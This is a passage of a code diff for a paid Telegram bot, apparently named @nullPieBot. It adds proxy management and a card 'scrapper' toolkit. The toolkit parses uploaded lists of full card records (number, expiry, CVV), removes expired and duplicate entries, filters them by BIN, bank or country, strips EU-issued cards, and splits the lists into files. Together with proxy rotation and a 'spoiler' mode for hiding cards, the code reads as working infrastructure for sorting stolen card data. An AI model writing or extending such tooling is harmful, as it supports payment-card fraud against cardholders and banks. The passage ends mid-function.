+        parse_mode="HTML",
+    )
+
+    try:
+        counts = await asyncio.to_thread(restore_all_from_dict, dump)
+    except Exception as e:
+        logger.exception("DB import failed")
+        await status.edit_text(
+            f'{ui_head("𝗜𝗠𝗣𝗢𝗥𝗧 𝗙𝗔𝗜𝗟𝗘𝗗", E_FAIL)}\n\n'
+            f'{ui_note("Restore aborted")}\n'
+            f'<code>{html.escape(str(e))}</code>',
+            parse_mode="HTML",
+        )
+        return
+
+    lines = [ui_kv(k, v) for k, v in counts.items()]
+    await status.edit_text(
+        f'{ui_head("𝗜𝗠𝗣𝗢𝗥𝗧 𝗗𝗢𝗡𝗘", E_OK)}\n\n'
+        + "\n".join(lines)
+        + f'\n\n{ui_note("Caches cleared")}',
+        parse_mode="HTML",
+    )
+
+MAX_PROXY_DISPLAY = 10
+
+async def _proxy_text(uid: int) -> str:
+    proxies = await asyncio.to_thread(get_user_proxies, uid)
+    if not proxies:
+        return (
+            f'{ui_head("𝗣𝗥𝗢𝗫𝗬", E_GEAR)}\n\n'
+            f'{ui_note("No proxies set")}'
+        )
+    shown = proxies[:MAX_PROXY_DISPLAY]
+    lines = []
+    for i, p in enumerate(shown, 1):
+        lines.append(f"<code>{i}</code>{TAB}<code>{html.escape(p)}</code>")
+    text = (
+        f'{ui_head("𝗣𝗥𝗢𝗫𝗬", E_GEAR)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", len(proxies))}\n\n'
+        + "\n".join(lines)
+    )
+    if len(proxies) > MAX_PROXY_DISPLAY:
+        shown_label = f"Showing {MAX_PROXY_DISPLAY}/{len(proxies)}"
+        text += f"\n\n{ui_note(shown_label)}"
+    return text
+
+proxy_buttons = {
+    "inline_keyboard": [
+        [
+            {
+                "text": "𝗔𝗱𝗱",
+                "callback_data": "pxy:add",
+                "style": "success",
+                "icon_custom_emoji_id": "5296587908906511469",
+            },
+            {
+                "text": "𝗥𝗲𝗺𝗼𝘃𝗲",
+                "callback_data": "pxy:remove",
+                "style": "danger",
+                "icon_custom_emoji_id": "4915853119839011973",
+            },
+        ],
+        [
+            {
+                "text": "𝗖𝗵𝗲𝗰𝗸",
+                "callback_data": "pxy:check",
+                "style": "primary",
+                "icon_custom_emoji_id": "5359719332542718652",
+            },
+        ],
+    ]
+}
+
+async def proxy_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    uid = message.from_user.id
+    await message.reply(
+        await _proxy_text(uid),
+        parse_mode="HTML",
+        reply_markup=proxy_buttons,
+    )
+
+async def callback_pxy_add(call: types.CallbackQuery, state: FSMContext):
+    await call.answer()
+    await ProxyStates.waiting_add.set()
+    await call.message.edit_text(
+        f'{ui_head("𝗔𝗗𝗗 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
+        f'{ui_cmd("host:port", "no auth")}\n'
+        f'{ui_cmd("host:port:user:pass", "with auth")}\n\n'
+        f'{ui_note("One per line, or send a .txt file")}',
+        parse_mode="HTML",
+    )
+
+def _parse_proxy_lines(text: str) -> list[str]:
+    proxies = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        parts = line.split(":")
+        if len(parts) in (2, 4):
+            proxies.append(line)
+    return proxies
+
+async def callback_pxy_check(call: types.CallbackQuery):
+    uid = call.from_user.id
+    proxies = await asyncio.to_thread(get_user_proxies, uid)
+    if not proxies:
+        await call.answer("No proxies to check", show_alert=True)
+        return
+
+    await call.answer()
+    total = len(proxies)
+    try:
+        await call.message.edit_text(
+            f'{ui_head("𝗖𝗛𝗘𝗖𝗞𝗜𝗡𝗚 𝗣𝗥𝗢𝗫𝗜𝗘𝗦", E_LOADING)}\n\n'
+            f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}',
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+
+    # Validate concurrently (capped) — validate_proxy hits api.ipify.org
+    # through each proxy with a 20s timeout.
+    sem = asyncio.Semaphore(20)
+
+    async def _check(p):
+        async with sem:
+            return await validate_proxy(p)
+
+    results = await asyncio.gather(*[_check(p) for p in proxies], return_exceptions=True)
+
+    alive: list[str] = []
+    dead: list[str] = []
+    for p, r in zip(proxies, results):
+        if isinstance(r, Exception) or r.get("status") != "Alive":
+            dead.append(p)
+        else:
+            alive.append(p)
+
+    for p in dead:
+        try:
+            await asyncio.to_thread(remove_user_proxy, uid, p)
+        except Exception:
+            pass
+
+    text = (
+        f'{ui_head("𝗣𝗥𝗢𝗫𝗬 𝗖𝗛𝗘𝗖𝗞", E_OK)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+        f'{ui_kv("𝗔𝗹𝗶𝘃𝗲", len(alive))}\n'
+        f'{ui_kv("𝗗𝗲𝗮𝗱", len(dead))}'
+    )
+    if dead:
+        text += f"\n\n{ui_note('Dead proxies were removed')}"
+        shown = "\n".join(f"<code>{html.escape(p)}</code>" for p in dead[:10])
+        text += f"\n\n{shown}"
+        if len(dead) > 10:
+            more_label = f"+{len(dead) - 10} more"
+            text += f"\n{ui_note(more_label)}"
+    try:
+        await call.message.edit_text(text, parse_mode="HTML", reply_markup=proxy_buttons)
+    except Exception:
+        pass
+
+async def _add_proxies_bulk(message: types.Message, raw_text: str):
+    uid = message.from_user.id
+    proxy_list = _parse_proxy_lines(raw_text)
+    if not proxy_list:
+        await message.reply(
+            f'{ui_head("𝗔𝗗𝗗 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+            f'{ui_note("No valid proxies found")}\n\n'
+            f'{ui_cmd("host:port", "no auth")}\n'
+            f'{ui_cmd("host:port:user:pass", "with auth")}',
+            parse_mode="HTML",
+            reply_markup=proxy_buttons,
+        )
+        return
+
+    if len(proxy_list) == 1:
+        proxy_str = proxy_list[0]
+        checking = await message.reply(
+            f'{ui_head("𝗩𝗔𝗟𝗜𝗗𝗔𝗧𝗜𝗡𝗚", E_LOADING)}\n\n'
+            f'{ui_note("Checking proxy")}',
+            parse_mode="HTML",
+        )
+        result = await validate_proxy(proxy_str)
+        if result["status"] == "Alive":
+            await asyncio.to_thread(add_user_proxy, uid, proxy_str)
+            ip_display = result.get("ip") or "N/A"
+            ping = result.get("response_time") or "N/A"
+            await checking.edit_text(
+                f'{ui_head("𝗣𝗥𝗢𝗫𝗬 𝗔𝗗𝗗𝗘𝗗", E_OK)}\n\n'
+                f'<b>𝗣𝗿𝗼𝘅𝘆</b>{TAB}<code>{html.escape(proxy_str)}</code>\n'
+                f'<b>𝗜𝗣</b>{TAB}<code>{html.escape(str(ip_display))}</code>\n'
+                f'<b>𝗣𝗶𝗻𝗴</b>{TAB}<code>{html.escape(str(ping))}</code>',
+                parse_mode="HTML",
+                reply_markup=proxy_buttons,
+            )
+        else:
+            err = result.get("error") or "Connection failed"
+            await checking.edit_text(
+                f'{ui_head("𝗣𝗥𝗢𝗫𝗬 𝗗𝗘𝗔𝗗", E_FAIL)}\n\n'
+                f'<b>𝗣𝗿𝗼𝘅𝘆</b>{TAB}<code>{html.escape(proxy_str)}</code>\n'
+                f'<b>𝗘𝗿𝗿𝗼𝗿</b>{TAB}<code>{html.escape(str(err))}</code>',
+                parse_mode="HTML",
+                reply_markup=proxy_buttons,
+            )
+        return
+
+    total = len(proxy_list)
+    status_msg = await message.reply(
+        f'{ui_head("𝗩𝗔𝗟𝗜𝗗𝗔𝗧𝗜𝗡𝗚", E_LOADING)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}',
+        parse_mode="HTML",
+    )
+
+    alive = 0
+    dead = 0
+    sem = asyncio.Semaphore(10)
+
+    async def check_one(p: str):
+        nonlocal alive, dead
+        async with sem:
+            r = await validate_proxy(p)
+            if r["status"] == "Alive":
+                await asyncio.to_thread(add_user_proxy, uid, p)
+                alive += 1
+            else:
+                dead += 1
+
+    await asyncio.gather(*(check_one(p) for p in proxy_list))
+
+    await status_msg.edit_text(
+        f'{ui_head("𝗠𝗔𝗦𝗦 𝗣𝗥𝗢𝗫𝗬 𝗔𝗗𝗗", E_OK)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+        f'{ui_kv("𝗔𝗹𝗶𝘃𝗲", alive)}\n'
+        f'{ui_kv("𝗗𝗲𝗮𝗱", dead)}',
+        parse_mode="HTML",
+        reply_markup=proxy_buttons,
+    )
+
+async def proxy_add_message(message: types.Message, state: FSMContext):
+    await state.finish()
+    await _add_proxies_bulk(message, message.text or "")
+
+async def proxy_add_document(message: types.Message, state: FSMContext):
+    await state.finish()
+    try:
+        file_info = await message.bot.get_file(message.document.file_id)
+        raw = await message.bot.download_file(file_info.file_path)
+        data = raw.read() if hasattr(raw, "read") else b""
+        text = data.decode("utf-8", errors="ignore")
+    except Exception:
+        await message.reply(
+            f'{ui_head("𝗔𝗗𝗗 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+            f'{ui_note("Failed to read file")}',
+            parse_mode="HTML",
+            reply_markup=proxy_buttons,
+        )
+        return
+    await _add_proxies_bulk(message, text)
+
+async def callback_pxy_remove(call: types.CallbackQuery, state: FSMContext):
+    await call.answer()
+    uid = call.from_user.id
+    proxies = await asyncio.to_thread(get_user_proxies, uid)
+    if not proxies:
+        await call.answer("No proxies to remove", show_alert=True)
+        return
+    await ProxyStates.waiting_remove.set()
+    await call.message.edit_text(
+        f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
+        f'{ui_note("Send the proxy to remove, or all to clear the list")}',
+        parse_mode="HTML",
+    )
+
+async def proxy_remove_message(message: types.Message, state: FSMContext):
+    await state.finish()
+    uid = message.from_user.id
+    raw = message.text.strip()
+    if raw.lower() == "all":
+        await asyncio.to_thread(remove_user_proxy, uid, "all")
+        await message.reply(
+            f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_OK)}\n\n'
+            f'{ui_note("All proxies removed")}',
+            parse_mode="HTML",
+            reply_markup=proxy_buttons,
+        )
+    else:
+        ok = await asyncio.to_thread(remove_user_proxy, uid, raw)
+        if ok:
+            await message.reply(
+                f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_OK)}\n\n'
+                f'{ui_note("Proxy removed")}',
+                parse_mode="HTML",
+                reply_markup=proxy_buttons,
+            )
+        else:
+            await message.reply(
+                f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+                f'{ui_note("Proxy not found")}',
+                parse_mode="HTML",
+                reply_markup=proxy_buttons,
+            )
+
+# ── Spoiler Command ──────────────────────────────────────────────────────────
+
+async def spoiler_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    uid = message.from_user.id
+    args = (message.text or "").split(maxsplit=1)
+    arg = args[1].strip().lower() if len(args) > 1 else ""
+
+    if arg == "on":
+        set_spoiler(uid, True)
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗢𝗜𝗟𝗘𝗥', E_OK)}\n\n"
+            f"{ui_note('Spoiler mode enabled — cards and BINs are hidden')}",
+            parse_mode="HTML",
+        )
+    elif arg == "off":
+        set_spoiler(uid, False)
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗢𝗜𝗟𝗘𝗥', E_DOT_OFF)}\n\n"
+            f"{ui_note('Spoiler mode disabled — details show normally')}",
+            parse_mode="HTML",
+        )
+    else:
+        current = "𝗢𝗡" if is_spoiler_enabled(uid) else "𝗢𝗙𝗙"
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗢𝗜𝗟𝗘𝗥', E_BOLT)}\n\n"
+            f"{ui_kv('𝗦𝘁𝗮𝘁𝘂𝘀', current)}\n\n"
+            f"{ui_cmd('/spoiler on', 'hide cards and BINs')}\n"
+            f"{ui_cmd('/spoiler off', 'show details normally')}",
+            parse_mode="HTML",
+        )
+
+# ── Scrapper toolkit (/clean, /split, /fbin, /fco, /fbank) ───────────────────
+
+E_TRASH   = '<tg-emoji emoji-id="5258165702707125574">🗑</tg-emoji>'
+E_TOTAL   = '<tg-emoji emoji-id="5296587908906511469">📊</tg-emoji>'
+E_GREEN   = '<tg-emoji emoji-id="5260726538302660868">✅</tg-emoji>'
+
+def _need_reply_file(message: types.Message) -> bool:
+    return bool(
+        message.reply_to_message
+        and message.reply_to_message.document
+        and (message.reply_to_message.document.file_name or "").endswith(".txt")
+    )
+
+async def _download_reply_text(message: types.Message) -> str:
+    reply = message.reply_to_message
+    if not reply or not reply.document:
+        return ""
+    fi = await message.bot.get_file(reply.document.file_id)
+    raw = await message.bot.download_file(fi.file_path)
+    data = raw.read() if hasattr(raw, "read") else b""
+    return data.decode("utf-8", errors="ignore")
+
+def _parse_cards_from_text(text: str) -> list[str]:
+    cards = []
+    for chunk in re.split(r"[\r\n,;]+", text or ""):
+        c = _parse_card(chunk.strip())
+        if c:
+            cards.append(c)
+    return cards
+
+def _filter_expired_cards(cards: list[str]) -> tuple[list[str], int]:
+    from datetime import datetime
+    now = datetime.utcnow()
+    live, exp = [], 0
+    for c in cards:
+        parts = c.split("|")
+        if len(parts) < 3:
+            live.append(c)
+            continue
+        try:
+            mm = int(parts[1])
+            yy = int(parts[2])
+            if yy < 100:
+                yy += 2000
+            if yy < now.year or (yy == now.year and mm < now.month):
+                exp += 1
+            else:
+                live.append(c)
+        except (ValueError, IndexError):
+            live.append(c)
+    return live, exp
+
+def _remove_duplicate_cards(cards: list[str]) -> tuple[list[str], int]:
+    seen = set()
+    unique = []
+    for c in cards:
+        key = c.split("|")[0]
+        if key not in seen:
+            seen.add(key)
+            unique.append(c)
+    return unique, len(cards) - len(unique)
+
+def _user_tag(message: types.Message) -> str:
+    if message.from_user.username:
+        return f"@{message.from_user.username}"
+    return html.escape(message.from_user.first_name or "User")
+
+def _result_caption(
+    title_a: str,
+    title_b: str,
+    message: types.Message,
+    stats: list[tuple[str, str, str]],
+    icon: str = None,
+    footer_label: str = "𝗖𝗹𝗲𝗮𝗻𝗲𝗱 𝗯𝘆",
+) -> str:
+    done = icon if icon is not None else E_OK
+    lines = [ui_head(f"{title_a} {title_b}", done), ""]
+    # Row values arrive pre-escaped from the callers, so they are spliced into
+    # <code> directly — ui_kv would escape them a second time. The per-row emoji
+    # slot stays in the tuple but is not rendered: one icon per block, in the head.
+    for _emoji, label, value in stats:
+        lines.append(f"<b>{label}</b>{TAB}<code>{value}</code>")
+    lines.append("")
+    lines.append(ui_kv(footer_label, _user_tag(message), mono=False, emoji=E_SPARKLE))
+    return "\n".join(lines)
+
+async def _send_file_result(
+    message: types.Message,
+    status_msg: types.Message,
+    cards: list[str],
+    caption_html: str,
+    prefix: str = "result",
+):
+    fname = f"@nullPieBot_{prefix}.txt"
+    path = os.path.join(tempfile.gettempdir(), fname)
+    try:
+        with open(path, "w", encoding="utf-8") as f:
+            f.write("\n".join(cards))
+        await status_msg.delete()
+        await message.reply_document(
+            types.InputFile(path), caption=caption_html, parse_mode="HTML"
+        )
+    finally:
+        try:
+            os.unlink(path)
+        except OSError:
+            pass
+
+async def clean_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗖𝗟𝗘𝗔𝗡', E_WARN)}\n\n"
+            f"{ui_cmd('/clean', 'reply to a .txt file')}",
+            parse_mode="HTML",
+        )
+        return
+    status = await message.reply(
+        f"{ui_head('𝗖𝗟𝗘𝗔𝗡𝗘𝗥', E_LOADING)}\n\n"
+        f"{ui_note('Processing cards…')}",
+        parse_mode="HTML",
+    )
+    try:
+        raw = await _download_reply_text(message)
+        cards = _parse_cards_from_text(raw)
+        live, exp_count = _filter_expired_cards(cards)
+        unique, dupes = _remove_duplicate_cards(live)
+        if not unique:
+            await status.edit_text(
+                _result_caption(
+                    "𝗖𝗟𝗘𝗔𝗡𝗘𝗥", "𝗥𝗘𝗦𝗨𝗟𝗧", message,
+                    [
+                        (E_TOTAL, "𝗣𝗮𝗿𝘀𝗲𝗱", str(len(cards))),
+                        (E_FAIL, "𝗘𝘅𝗽𝗶𝗿𝗲𝗱", str(exp_count)),
+                        (E_TRASH, "𝗗𝘂𝗽𝗲𝘀", str(dupes)),
+                        (E_WARN, "𝗟𝗶𝘃𝗲", "0"),
+                    ],
+                    icon=E_FAIL,
+                ),
+                parse_mode="HTML",
+            )
+            return
+        cap = _result_caption(
+            "𝗖𝗟𝗘𝗔𝗡𝗘𝗥", "𝗥𝗘𝗦𝗨𝗟𝗧", message,
+            [
+                (E_STAR, "𝗧𝗼𝘁𝗮𝗹", str(len(cards))),
+                (E_OK, "𝗟𝗶𝘃𝗲", str(len(unique))),
+                (E_FAIL, "𝗘𝘅𝗽𝗶𝗿𝗲𝗱", str(exp_count)),
+                (E_TRASH, "𝗗𝘂𝗽𝗲𝘀", str(dupes)),
+                (E_BOLT, "𝗙𝗼𝗿𝗺𝗮𝘁", "cc|mm|yyyy|cvv"),
+            ],
+        )
+        await _send_file_result(message, status, unique, cap, "cleaned")
+    except Exception as e:
+        await status.edit_text(
+            f"{ui_head('𝗖𝗟𝗘𝗔𝗡', E_FAIL)}\n\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', f'<code>{html.escape(str(e))}</code>', mono=False)}",
+            parse_mode="HTML",
+        )
+
+async def split_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = message.text.split()
+    if len(tokens) < 2 or not tokens[1].isdigit():
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗟𝗜𝗧', E_WARN)}\n\n"
+            f"{ui_cmd('/split 5', 'reply to a .txt file')}",
+            parse_mode="HTML",
+        )
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗟𝗜𝗧', E_WARN)}\n\n"
+            f"{ui_note('Reply to a .txt file with the cards')}",
+            parse_mode="HTML",
+        )
+        return
+    num_parts = int(tokens[1])
+    if num_parts < 2 or num_parts > 2000:
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗟𝗜𝗧', E_WARN)}\n\n"
+            f"{ui_note('Parts must be between <code>2</code> and <code>2000</code>')}",
+            parse_mode="HTML",
+        )
+        return
+    status = await message.reply(
+        f"{ui_head('𝗦𝗣𝗟𝗜𝗧𝗧𝗘𝗥', E_LOADING)}\n\n"
+        f"{ui_kv('𝗣𝗮𝗿𝘁𝘀', num_parts)}",
+        parse_mode="HTML",
+    )
+    try:
+        raw = await _download_reply_text(message)
+        lines = [l.strip() for l in raw.splitlines() if l.strip()]
+        if len(lines) < num_parts:
+            await status.edit_text(
+                f"{ui_head('𝗦𝗣𝗟𝗜𝗧', E_FAIL)}\n\n"
+                f"{ui_note('File has fewer lines than the requested parts')}\n"
+                f"{ui_kv('𝗟𝗶𝗻𝗲𝘀', len(lines))}\n"
+                f"{ui_kv('𝗣𝗮𝗿𝘁𝘀', num_parts)}",
+                parse_mode="HTML",
+            )
+            return
+        chunk_size = math.ceil(len(lines) / num_parts)
+        parts = [lines[i:i + chunk_size] for i in range(0, len(lines), chunk_size)]
+        await status.delete()
+        for idx, part in enumerate(parts, 1):
+            cap = _result_caption(
+                "𝗦𝗣𝗟𝗜𝗧𝗧𝗘𝗥", "𝗥𝗘𝗦𝗨𝗟𝗧", message,
+                [
+                    (E_BOLT, "𝗣𝗮𝗿𝘁", f"{idx}/{len(parts)}"),
+                    (E_OK, "𝗟𝗶𝗻𝗲𝘀", str(len(part))),
+                    (E_TOTAL, "𝗧𝗼𝘁𝗮𝗹", str(len(lines))),
+                ],
+                footer_label="𝗦𝗽𝗹𝗶𝘁 𝗯𝘆",
+            )
+            fname = f"@nullPieBot_part{idx}.txt"
+            path = os.path.join(tempfile.gettempdir(), fname)
+            try:
+                with open(path, "w", encoding="utf-8") as f:
+                    f.write("\n".join(part))
+                await message.reply_document(
+                    types.InputFile(path), caption=cap, parse_mode="HTML"
+                )
+            finally:
+                try:
+                    os.unlink(path)
+                except OSError:
+                    pass
+    except Exception as e:
+        await message.reply(
+            f"{ui_head('𝗦𝗣𝗟𝗜𝗧', E_FAIL)}\n\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', f'<code>{html.escape(str(e))}</code>', mono=False)}",
+            parse_mode="HTML",
+        )
+
+async def fbin_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = message.text.split()
+    if len(tokens) < 2 or not tokens[1].isdigit():
+        await message.reply(
+            f"{ui_head('𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥', E_WARN)}\n\n"
+            f"{ui_cmd('/fbin 515462', 'reply to a .txt file')}",
+            parse_mode="HTML",
+        )
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥', E_WARN)}\n\n"
+            f"{ui_note('Reply to a .txt file with the cards')}",
+            parse_mode="HTML",
+        )
+        return
+    bp = tokens[1][:8]
+    status = await message.reply(
+        f"{ui_head('𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥', E_LOADING)}\n\n"
+        f"{ui_kv('𝗕𝗜𝗡', bp)}",
+        parse_mode="HTML",
+    )
+    try:
+        raw = await _download_reply_text(message)
+        cards = _parse_cards_from_text(raw)
+        live, exp = _filter_expired_cards(cards)
+        filtered = [c for c in live if c.split("|")[0].startswith(bp)]
+        unique, dupes = _remove_duplicate_cards(filtered)
+        if not unique:
+            await status.edit_text(
+                _result_caption(
+                    "𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥", "𝗥𝗘𝗦𝗨𝗟𝗧", message,
+                    [
+                        (E_BOLT, "𝗕𝗜𝗡", bp),
+                        (E_TOTAL, "𝗣𝗮𝗿𝘀𝗲𝗱", str(len(cards))),
+                        (E_OK, "𝗟𝗶𝘃𝗲", str(len(live))),
+                        (E_FAIL, "𝗘𝘅𝗽𝗶𝗿𝗲𝗱", str(exp)),
+                        (E_WARN, "𝗙𝗼𝘂𝗻𝗱", "0"),
+                    ],
+                    icon=E_FAIL,
+                    footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+                ),
+                parse_mode="HTML",
+            )
+            return
+        cap = _result_caption(
+            "𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥", "𝗥𝗘𝗦𝗨𝗟𝗧", message,
+            [
+                (E_BOLT, "𝗕𝗜𝗡", bp),
+                (E_STAR, "𝗧𝗼𝘁𝗮𝗹", str(len(cards))),
+                (E_OK, "𝗙𝗼𝘂𝗻𝗱", str(len(unique))),
+                (E_TRASH, "𝗗𝘂𝗽𝗲𝘀", str(dupes)),
+                (E_BOLT, "𝗙𝗼𝗿𝗺𝗮𝘁", "cc|mm|yyyy|cvv"),
+            ],
+            footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+        )
+        await _send_file_result(message, status, unique, cap, f"fbin_{bp}")
+    except Exception as e:
+        await status.edit_text(
+            f"{ui_head('𝗕𝗜𝗡 𝗙𝗜𝗟𝗧𝗘𝗥', E_FAIL)}\n\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', f'<code>{html.escape(str(e))}</code>', mono=False)}",
+            parse_mode="HTML",
+        )
+
+async def _filter_by_bin_field(message: types.Message, label: str, field: str, query: str):
+    status = await message.reply(
+        f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥', E_LOADING)}\n\n"
+        f"{ui_kv(label, query)}",
+        parse_mode="HTML",
+    )
+    try:
+        raw = await _download_reply_text(message)
+        cards = _parse_cards_from_text(raw)
+        live, exp = _filter_expired_cards(cards)
+        filtered = []
+        bin_cache: dict[str, dict] = {}
+        for c in live:
+            b6 = c.split("|")[0][:6]
+            if b6 not in bin_cache:
+                info = await lookup_bin_info(b6)
+                bin_cache[b6] = info or {}
+            d = bin_cache[b6]
+            if not d:
+                continue
+            if field == "bank":
+                val = (d.get("bank") or "").upper()
+            else:
+                val = (d.get("country") or d.get("emoji") or "").upper()
+                cname = (d.get("country") or "").upper()
+                if query.upper() in cname:
+                    filtered.append(c)
+                    continue
+            if query.upper() in val:
+                filtered.append(c)
+        unique, dupes = _remove_duplicate_cards(filtered)
+        if not unique:
+            await status.edit_text(
+                _result_caption(
+                    "𝗙𝗜𝗟𝗧𝗘𝗥", label, message,
+                    [
+                        (E_BOLT, label, html.escape(query)),
+                        (E_TOTAL, "𝗣𝗮𝗿𝘀𝗲𝗱", str(len(cards))),
+                        (E_OK, "𝗟𝗶𝘃𝗲", str(len(live))),
+                        (E_FAIL, "𝗘𝘅𝗽𝗶𝗿𝗲𝗱", str(exp)),
+                        (E_WARN, "𝗙𝗼𝘂𝗻𝗱", "0"),
+                    ],
+                    icon=E_FAIL,
+                    footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+                ),
+                parse_mode="HTML",
+            )
+            return
+        cap = _result_caption(
+            "𝗙𝗜𝗟𝗧𝗘𝗥", label, message,
+            [
+                (E_BOLT, label, html.escape(query)),
+                (E_STAR, "𝗧𝗼𝘁𝗮𝗹", str(len(cards))),
+                (E_OK, "𝗙𝗼𝘂𝗻𝗱", str(len(unique))),
+                (E_TRASH, "𝗗𝘂𝗽𝗲𝘀", str(dupes)),
+                (E_BOLT, "𝗙𝗼𝗿𝗺𝗮𝘁", "cc|mm|yyyy|cvv"),
+            ],
+            footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+        )
+        await _send_file_result(message, status, unique, cap, f"f{field}_{query}")
+    except Exception as e:
+        await status.edit_text(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥', E_FAIL)}\n\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', f'<code>{html.escape(str(e))}</code>', mono=False)}",
+            parse_mode="HTML",
+        )
+
+_EU_COUNTRIES = {
+    "AUSTRIA", "BELGIUM", "BULGARIA", "CROATIA", "CYPRUS", "CZECH REPUBLIC",
+    "CZECHIA", "DENMARK", "ESTONIA", "FINLAND", "FRANCE", "GERMANY", "GREECE",
+    "HUNGARY", "IRELAND", "ITALY", "LATVIA", "LITHUANIA", "LUXEMBOURG", "MALTA",
+    "NETHERLANDS", "POLAND", "PORTUGAL", "ROMANIA", "SLOVAKIA", "SLOVENIA",
+    "SPAIN", "SWEDEN",
+}
+_EU_ISO2 = {
+    "AT", "BE", "BG", "HR", "CY", "CZ", "DK", "EE", "FI", "FR", "DE", "GR",
+    "HU", "IE", "IT", "LV", "LT", "LU", "MT", "NL", "PL", "PT", "RO", "SK",
+    "SI", "ES", "SE",
+}
+
+def _is_eu_bin(info: dict) -> bool:
+    country = (info.get("country") or "").upper().strip()
+    if country in _EU_COUNTRIES:
+        return True
+    emoji = (info.get("emoji") or "").upper().strip()
+    if emoji in _EU_ISO2:
+        return True
+    return False
+
+async def feu_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗘𝗨', E_WARN)}\n\n"
+            f"{ui_note('Reply to a .txt file with the cards')}",
+            parse_mode="HTML",
+        )
+        return
+    status = await message.reply(
+        f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗘𝗨', E_LOADING)}\n\n"
+        f"{ui_note('Parsing cards…')}",
+        parse_mode="HTML",
+    )
+    try:
+        raw = await _download_reply_text(message)
+        cards = _parse_cards_from_text(raw)
+        live, exp = _filter_expired_cards(cards)
+        total = len(live)
+        if not total:
+            await status.edit_text(
+                f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗘𝗨', E_FAIL)}\n\n"
+                f"{ui_note('No live cards in that file')}",
+                parse_mode="HTML",
+            )
+            return
+        filtered: list[str] = []
+        eu_hits = 0
+        bin_cache: dict[str, dict] = {}
+        last_edit = 0
+        for idx, c in enumerate(live, 1):
+            b6 = c.split("|")[0][:6]
+            if b6 not in bin_cache:
+                info = await lookup_bin_info(b6)
+                bin_cache[b6] = info or {}
+            d = bin_cache[b6]
+            if d and _is_eu_bin(d):
+                eu_hits += 1
+            else:
+                filtered.append(c)
+            if idx - last_edit >= 25 or idx == total:
+                last_edit = idx
+                try:
+                    await status.edit_text(
+                        f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗘𝗨', E_LOADING)}\n\n"
+                        f"{ui_kv('𝗦𝗰𝗮𝗻𝗻𝗲𝗱', f'{idx}/{total}')}\n"
+                        f"{ui_kv('𝗘𝗨 𝗛𝗶𝘁𝘀', eu_hits)}\n"
+                        f"{ui_kv('𝗞𝗲𝗽𝘁', len(filtered))}",
+                        parse_mode="HTML",
+                    )
+                except Exception:
+                    pass
+        unique, dupes = _remove_duplicate_cards(filtered)
+        if not unique:
+            await status.edit_text(
+                _result_caption(
+                    "𝗙𝗜𝗟𝗧𝗘𝗥", "𝗘𝗨", message,
+                    [
+                        (E_TOTAL, "𝗧𝗼𝘁𝗮𝗹", str(total)),
+                        (E_TRASH, "𝗘𝗨 𝗥𝗲𝗺𝗼𝘃𝗲𝗱", str(eu_hits)),
+                        (E_WARN, "𝗡𝗼𝗻-𝗘𝗨", "0"),
+                    ],
+                    icon=E_FAIL,
+                    footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+                ),
+                parse_mode="HTML",
+            )
+            return
+        cap = _result_caption(
+            "𝗙𝗜𝗟𝗧𝗘𝗥", "𝗘𝗨", message,
+            [
